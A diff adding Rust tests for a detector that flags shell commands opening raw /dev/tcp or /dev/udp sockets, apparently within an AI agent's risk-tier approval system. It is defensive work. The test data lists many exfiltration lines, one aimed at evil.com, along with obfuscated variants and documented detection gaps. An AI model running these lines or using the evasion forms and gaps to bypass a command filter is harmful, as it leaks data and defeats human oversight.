@@ -1,0 +1,105 @@
+use super::*;
+
+/// Every redirect operator, quoting and expansion form §4.7 names.
+#[test]
+fn socket_lines_match() {
+    for cmd in [
+        "cat f > /dev/tcp/1.2.3.4/80",
+        "cat f > /dev/udp/1.2.3.4/53",
+        "exec 3<>/dev/tcp/h/80",
+        "cat f &>/dev/tcp/h/80",
+        "cat f 2>/dev/tcp/h/80",
+        "cat f >>/dev/tcp/h/80",
+        "cat f >| /dev/tcp/h/80",
+        "bash -c 'cat f > /dev/tcp/h/80'",
+        "eval 'cat f > /dev/tcp/h/80'",
+        r#"cat f > "/dev/tcp/h/80""#,
+        r#"cat f > /dev/"tcp"/h/80"#,
+        r#"cat f > /dev/\tcp/h/80"#,
+        "cat f > /DEV/TCP/h/80",
+        "p=tcp; cat f > /dev/$p/h/80",
+        "cat f > /de${v}/tcp/h/80",
+        "d=dev/tcp/h/80; cat f > /$d",
+        "cat f > /dev/t*/h/80",
+        "cat f > /dev/{tcp,udp}/h/80",
+        "cat <<EOF\nexec 3<>/dev/tcp/h/80\nEOF",
+        // Backslash-newline is removed before bash splits words.
+        "cat </dev/t\\\ncp/127.0.0.1/80",
+        "cat </dev/\\\ntcp/127.0.0.1/80",
+        "cat < /de\\\nv/tcp/h/80",
+        "exec 3<>/dev/t\\\ncp/evil.com/443",
+        "echo hi >/dev/u\\\ndp/1.2.3.4/53",
+        "cat </\\\ndev/tcp/h/80",
+        "cat f > /dev/t\\\ncp/$h/80",
+        "cat <\\\n/dev/tcp/127.0.0.1/80",
+        // Not a redirect. One ask, never a lower tier (§4.7).
+        "grep -c /dev/tcp/ notes.md",
+    ] {
+        assert!(opens_raw_socket(cmd), "missed: {cmd}");
+    }
+}
+
+/// Ordinary redirects keep their tier: the floor must not make
+/// `cmd > $TMPDIR/out` ask.
+#[test]
+fn ordinary_lines_do_not_match() {
+    for cmd in [
+        "cat f > out.txt",
+        "python3 x.py > $TMPDIR/out",
+        "cmd > $x",
+        "cmd 2>/dev/null",
+        "cmd > /dev/stderr",
+        "cmd > /tmp/$x",
+        "cmd 2>&1",
+        "diff <(a) <(b)",
+        "cat <<EOF\nhi\nEOF",
+        "ls /dev/",
+    ] {
+        assert!(!opens_raw_socket(cmd), "matched: {cmd}");
+    }
+}
+
+/// The gaps the module doc names. If one of these starts matching, update
+/// the doc in the same commit.
+#[test]
+fn the_documented_gaps_are_still_gaps() {
+    for cmd in [
+        r"cat f > $'\x2fdev/tcp/h/80'",
+        "x=/dev; cat f > $x/tcp/h/80",
+        "python3 -c 'import socket; socket.create_connection((\"h\", 80))'",
+    ] {
+        assert!(!opens_raw_socket(cmd), "now matched, update the doc: {cmd}");
+    }
+}
+
+/// A run of operators is one redirection, read once. Reading a target from
+/// every character of the run made the scan quadratic in the run's length.
+#[test]
+fn an_operator_run_yields_one_target() {
+    const RUN: usize = 4096;
+    for op in [">", "<>", ">&"] {
+        let cmd = format!("echo hi {}/dev/tcp/h/80", op.repeat(RUN));
+        assert_eq!(redirect_targets(&cmd), vec!["/dev/tcp/h/80"], "op: {op}");
+    }
+}
+
+/// The record names the socket path the line used, not always `/dev/tcp`.
+#[test]
+fn the_trigger_names_the_path_that_matched() {
+    use crate::hitl::tool_tier::{RiskTier, classify_with_trigger};
+    let cases = [
+        ("cat f > /dev/tcp/h/80", TRIGGER_TCP),
+        ("cat f > /dev/udp/h/53", TRIGGER_UDP),
+        ("cat </dev/u\\\ndp/h/53", TRIGGER_UDP),
+        ("echo x | tee '/dev/udp/h/53'", TRIGGER_UDP),
+        ("cat </dev/udp/h/53 >/dev/tcp/h/80", TRIGGER_UDP),
+        ("cat f > /dev/t*/h/80", TRIGGER_EITHER),
+        ("cat f > /dev/$p/h/80", TRIGGER_EITHER),
+    ];
+    for (cmd, want) in cases {
+        let input = serde_json::json!({ "command": cmd });
+        let (tier, trigger) = classify_with_trigger("bash", Some(&input));
+        assert_eq!(tier, RiskTier::NetworkEgress, "{cmd}");
+        assert_eq!(trigger.as_deref(), Some(want), "{cmd}");
+    }
+}
